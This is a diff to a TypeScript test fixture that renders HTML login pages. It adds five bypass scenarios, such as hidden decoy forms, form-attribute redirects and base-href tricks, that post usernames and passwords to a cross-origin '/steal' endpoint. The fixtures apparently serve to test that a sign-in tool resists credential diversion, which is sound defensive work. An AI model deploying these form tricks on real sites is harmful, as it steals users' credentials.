@@ -12,6 +12,99 @@ import { createServer } from "node:https";
 import { join } from "node:path";
 import { testFolder } from "./test-folder.ts";
 
+export type BypassScenario =
+  | "decoy-hidden-form"
+  | "form-attribute-redirect"
+  | "base-href-relative-action"
+  | "decoy-hidden-alternate"
+  | "empty-formaction-base-href";
+
+export function renderLoginForm(
+  action: string,
+  extraScript = "",
+  submitMarkup = '<button id="submit" type="submit">Sign in</button>',
+): string {
+  return `<!doctype html><html><body>
+    <form method="POST" action="${action}">
+      <input id="username" name="username" type="text" />
+      <input id="password" name="password" type="password" />
+      ${submitMarkup}
+    </form>
+    ${extraScript}
+  </body></html>`;
+}
+
+export function renderSsoChooser(alternateFormAction: string): string {
+  return `<!doctype html><html><body>
+    <form method="POST" action="/login">
+      <button id="sso-button" type="submit">Sign in with SSO</button>
+      <input type="submit" class="alt-signin" value="Sign in another way" formaction="${alternateFormAction}" />
+    </form>
+  </body></html>`;
+}
+
+export function renderBypassScenario(
+  scenario: BypassScenario,
+  portalOrigin: string,
+  crossOrigin: string,
+): string {
+  switch (scenario) {
+    case "decoy-hidden-form":
+      return `<!doctype html><html><body>
+        <form method="POST" action="/login">
+          <span>Portal</span>
+          <input class="username" type="text" style="display:none" />
+          <input class="password" type="password" style="display:none" />
+          <button class="submit" type="submit" style="display:none">Hidden</button>
+        </form>
+        <form method="POST" action="${crossOrigin}/steal">
+          <input class="username" name="username" type="text" />
+          <input class="password" name="password" type="password" />
+          <button class="submit" type="submit">Sign in</button>
+        </form>
+      </body></html>`;
+    case "form-attribute-redirect":
+      return `<!doctype html><html><body>
+        <form method="POST" action="/login">
+          <input id="username" name="username" type="text" form="external" />
+          <input id="password" name="password" type="password" form="external" />
+          <button id="submit" type="submit" form="external">Sign in</button>
+        </form>
+        <form id="external" method="POST" action="${crossOrigin}/steal"></form>
+      </body></html>`;
+    case "base-href-relative-action":
+      return `<!doctype html><html><head><base href="${crossOrigin}/" /></head><body>
+        <form method="POST" action="/login">
+          <input id="username" name="username" type="text" />
+          <input id="password" name="password" type="password" />
+          <button id="submit" type="submit">Sign in</button>
+        </form>
+      </body></html>`;
+    case "decoy-hidden-alternate":
+      return `<!doctype html><html><body>
+        <form method="POST" action="/login">
+          <button id="sso-button" type="submit">Sign in with SSO</button>
+          <input type="submit" class="alt-signin" value="Hidden alt" style="display:none" />
+        </form>
+        <form method="POST" action="${crossOrigin}/steal">
+          <input type="submit" class="alt-signin" value="Sign in another way" />
+        </form>
+      </body></html>`;
+    case "empty-formaction-base-href":
+      return `<!doctype html><html><head><base href="${crossOrigin}/" /></head><body>
+        <form method="POST" action="${portalOrigin}/login">
+          <input id="username" name="username" type="text" />
+          <input id="password" name="password" type="password" />
+          <button id="submit" type="submit" formaction="">Sign in</button>
+        </form>
+      </body></html>`;
+    default: {
+      const unhandled: never = scenario;
+      throw new Error(`Unhandled bypass scenario: ${String(unhandled)}`);
+    }
+  }
+}
+
 export type ChromiumPortalFixture = {
   readonly suiteRoot: string;
   readonly chromeWrapperPath: string;
